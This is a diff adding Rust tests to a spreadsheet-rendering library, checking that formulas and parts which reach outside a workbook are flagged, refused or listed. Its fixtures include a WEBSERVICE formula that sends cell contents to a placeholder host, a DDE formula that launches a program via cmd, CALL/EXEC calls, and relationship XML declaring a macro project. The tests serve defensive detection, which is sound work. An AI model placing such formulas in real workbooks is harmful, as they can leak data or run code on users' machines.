@@ -1861,3 +1861,91 @@ fn odd_data_takes_little() {
     assert!(e.len() < 1_000_000, "{}", e.len());
     assert!(start.elapsed().as_secs() < 20, "{:?}", start.elapsed());
 }
+
+/// Formulas and links that reach out of the workbook are named, or refused.
+#[test]
+fn what_reaches_out_is_named() {
+    let closed = Limits {
+        closed: true,
+        ..Limits::default()
+    };
+    for (formula, out) in [
+        ("WEBSERVICE(\"https://a.example/?\"&A1)", true),
+        ("image(\"https://a.example/x\")", true),
+        ("IF(1,SUM(1,RTD(\"a.b\",,\"c\")),2)", true),
+        ("MAP(A1:A2,IMAGE)", true),
+        ("MAP(A1:A2,LAMBDA(x,WEBSERVICE(x)))", true),
+        ("HYPERLINK(\"file://a/b\",\"c\")", true),
+        ("HYPERLINK(\"\\\\a\\b\",\"c\")", true),
+        ("HYPERLINK(A1)", true),
+        ("HYPERLINK(\"https://a.example/\"&A1,\"c\")", false),
+        ("HYPERLINK((\"#S!A1\"))", false),
+        ("LEN(\"WEBSERVICE(1)\")", false),
+    ] {
+        let cells = serde_json::json!({ "B9": { "formula": formula } });
+        let doc = serde_json::json!({ "heseb": 1, "sheets": [{ "name": "S", "cells": cells }] });
+        let done = heseb::render(&doc.to_string(), &Limits::default()).expect(formula);
+        let says = |all: &[heseb::Problem]| all.iter().any(|w| w.message.contains("reach out of"));
+        assert_eq!(says(&done.warnings), out, "{formula}");
+        assert_eq!(
+            heseb::render(&doc.to_string(), &closed).is_err(),
+            out,
+            "{formula}"
+        );
+        // The same for changes of a workbook.
+        let empty = heseb::render(
+            r#"{"heseb":1,"sheets":[{"name":"S","cells":{"A1":1}}]}"#,
+            &Limits::default(),
+        );
+        let file = empty.expect("a workbook").xlsx;
+        let changes = serde_json::json!({ "heseb": 1, "cells": { "S": cells } }).to_string();
+        let edited = heseb::edit::edit(&file, &changes, &Limits::default()).expect(formula);
+        assert_eq!(says(&edited.warnings), out, "{formula}");
+        assert_eq!(
+            heseb::edit::edit(&file, &changes, &closed).is_err(),
+            out,
+            "{formula}"
+        );
+        // What a workbook holds is listed.
+        let seen = heseb::edit::inspect(&done.xlsx, &Limits::default()).expect("read");
+        let some = seen["outside"].as_object().is_some_and(|o| !o.is_empty());
+        assert!(some || !out, "{formula}: {seen}");
+    }
+    // Other programs and workbooks are never let in.
+    for formula in [
+        "cmd|'/c calc'!A0",
+        "[1]S!A1",
+        "CALL(\"a\",\"b\",\"J\")",
+        "EXEC(\"a\")",
+    ] {
+        let cells = serde_json::json!({ "B9": { "formula": formula } });
+        let doc = serde_json::json!({ "heseb": 1, "sheets": [{ "name": "S", "cells": cells }] });
+        assert!(
+            heseb::render(&doc.to_string(), &Limits::default()).is_err(),
+            "{formula}"
+        );
+    }
+    // In names and rules as well.
+    for more in [
+        r#""names":{"N":{"refers":"=WEBSERVICE(\"https://a.example\")"}},"sheets":[{"name":"S"}]"#,
+        r#""sheets":[{"name":"S","conditional":[{"range":"A1","formula":"=WEBSERVICE(A1)=1","bold":true}]}]"#,
+    ] {
+        let text = format!("{{\"heseb\":1,{more}}}");
+        let e = heseb::render(&text, &closed).expect_err("refused");
+        assert!(e.to_string().contains("reaches out"), "{e}");
+    }
+}
+
+/// Macros and links to the outside in a workbook are listed by `inspect`.
+#[test]
+fn what_a_workbook_brings_along_is_listed() {
+    let rels = r#"<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="r1" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="x.bin"/><Relationship Id="r2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="http://a.example/i.png" TargetMode="External"/><Relationship Id="r3" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="file:///a" TargetMode="External"/><Relationship Id="r4" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://a.example" TargetMode="External"/></Relationships>"#;
+    let mut all = excel_parts(CT_BOOK, SHEET1);
+    all.push(("xl/drawings/_rels/drawing9.xml.rels".into(), rels.into()));
+    let file = zip_of(&all);
+    let seen = heseb::edit::inspect(&file, &Limits::default()).expect("read");
+    assert_eq!(
+        seen["outside"],
+        serde_json::json!({ "CUBEVALUE": 3, "macros": 1, "other parts from outside": 1, "links to files or programs": 1 })
+    );
+}
